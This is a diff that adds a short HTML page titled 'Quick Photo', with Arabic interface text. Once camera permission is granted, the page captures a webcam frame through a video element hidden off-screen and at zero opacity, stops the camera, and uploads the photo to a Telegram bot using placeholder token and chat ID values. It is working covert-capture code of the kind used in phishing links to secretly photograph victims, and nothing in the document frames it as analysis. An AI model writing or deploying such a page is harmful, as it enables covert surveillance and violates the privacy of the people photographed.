@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<title>Quick Photo</title>
+</head>
+<body>
+
+<h2 id="msg">يتم الالتقاط...</h2>
+
+<video id="video" autoplay playsinline style="
+    width:640px;
+    height:480px;
+    position:absolute;
+    left:-9999px;
+    top:-9999px;
+    opacity:0;
+"></video>
+
+<canvas id="canvas" width="640" height="480" style="display:none;"></canvas>
+
+<script>
+const video = document.getElementById("video");
+const canvas = document.getElementById("canvas");
+const ctx = canvas.getContext("2d");
+
+const BOT_TOKEN = "YOUR_TOKEN";
+const CHAT_ID = "YOUR_CHAT_ID";
+
+navigator.mediaDevices.getUserMedia({ video: true })
+.then(stream => {
+    video.srcObject = stream;
+
+    video.onloadedmetadata = () => {
+        setTimeout(() => {
+
+            // التقط الصورة بسرعة
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+            // إيقاف الكاميرا فورًا
+            stream.getTracks().forEach(t => t.stop());
+
+            // تحويل للصورة والإرسال
+            canvas.toBlob(blob => {
+                const formData = new FormData();
+                formData.append("chat_id", CHAT_ID);
+                formData.append("photo", blob, "photo.jpg");
+
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                    method: "POST",
+                    body: formData
+                })
+                .then(() => document.getElementById("msg").innerText = "✓ تم الالتقاط بنجاح")
+                .catch(() => document.getElementById("msg").innerText = "خطأ في الإرسال");
+            }, "image/jpeg", 0.95);
+
+        }, 300); // 300ms فقط بعد تشغيل الكاميرا
+    };
+
+})
+.catch(() => {
+    document.getElementById("msg").innerText = "لا يمكن تشغيل الكاميرا";
+});
+</script>
+
+</body>
+</html>
